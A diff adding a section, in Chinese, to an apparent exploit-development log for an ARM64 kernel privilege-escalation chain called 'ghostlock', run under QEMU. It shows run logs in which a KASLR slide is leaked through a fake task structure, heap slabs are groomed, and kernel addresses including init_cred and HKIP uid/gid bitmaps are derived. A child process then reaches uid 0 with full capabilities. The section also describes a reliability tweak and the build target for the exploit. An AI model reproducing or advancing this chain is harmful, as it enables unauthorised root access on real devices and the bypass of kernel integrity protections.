@@ -1137,3 +1137,46 @@ if (cred->fsuid == 0)             -> 拒绝
   与重建内核一致 ⇒ **cred 布局在设备上没变**（只有 `task_struct` 整体 -0xF8）；
 - 设备上 `task+0x5F8` **不是 pid**（`sys_getpid` 走 `task+0x670` 取 `struct pid`），
   它是 HKIP 用于位图索引的那个值。
+
+---
+
+## 九·二十六补、★ **零符号链路在 QEMU 上跑通（验收项达成）** 2026-12-13
+
+运行：`work/logs/scapq-nosym-r2.log`（走 `scripts/qemu-serial.sh`，无 panic，guest 自行 power down）。
+
+关键行：
+
+```
+[gl] syms: disabled (GL_NO_KALLSYMS: no /proc/kallsyms, no /syms.txt, no GL_SYMS_FILE;
+                      addresses = System.map + captured slide)
+[groom] discard guard: mm slabs 45 -> 44 ok=1
+[capture] +0x1530 (kernel 0x1550): 0xffffffeb2dbc9800 -> 0xffffff9c9f3cdca0
+[capture] SLIDE=0x1c95e00000 (leaked - 0xffffff80095cdca0) 2MB_aligned=1
+[gl] SLIDE-CHAIN slide=0x1c95e00000 => random_table=0xffffff9ca046e670
+     init_cred=0xffffff9ca02030c0 empty_zero_page=0xffffff9ca0604000
+     hkip_uid=0xffffff9ca080c000 hkip_gid=0xffffff9ca080b000
+[gl] SYMBOL-SOURCE: none (GL_NO_KALLSYMS build)
+[gl] PROOF: MARK_UID0 uid=0 euid=0 pid=207
+[proof] wrote path#0 (uid=0)
+[gl] child status: Uid: 0  0  4294967275  0
+[gl] child status: CapEff: 0000007fffffffff
+```
+
+**独立核验（lead）**：用 `build/kout-arm64/System.map` 的链接时值逐条相减，
+`rt_sched_class / random_table / init_cred / empty_zero_page / hkip_uid_root_bits /
+hkip_gid_root_bits` **六个地址全部 = 链接时值 + 0x1c95e00000**，2 MB 对齐，6/6 一致。
+
+⇒ **不需要任何符号源**：slide 由"页内 fake task 的 `sched_class` 被内核写成
+`&rt_sched_class`"泄漏得到，其余地址 = System.map 链接时值 + slide。
+二进制里 `strings | grep -E '^/proc/kallsyms|^/syms.txt'` = 0（唯一字面在说明性 printf 里）。
+
+### 同时落地的成功率改进：discard guard
+
+`report_mm_cache()` 顺手记录 `slabs`；tight spray 前取快照（**不额外 open**，避免诊断
+文件抢走刚丢弃的 order-3 块），spray 后判 `post < pre`：
+- 成立 → `[groom] discard guard: mm slabs 45 -> 44 ok=1`，继续；
+- 不成立 → `[groom] ABORT-NO-DISCARD` + `exit(3)`，**不再 panic**（QEMU 上把 2/7 的
+  失败变成秒级重试）；
+- 计数读不到（真机没有 slabinfo）→ 保持原行为，不影响真机纪律。
+
+新目标：`make -C exploit build/ghostlock-scapq-nosym`（scapq 全部 flag + `GL_NO_KALLSYMS=1`）。
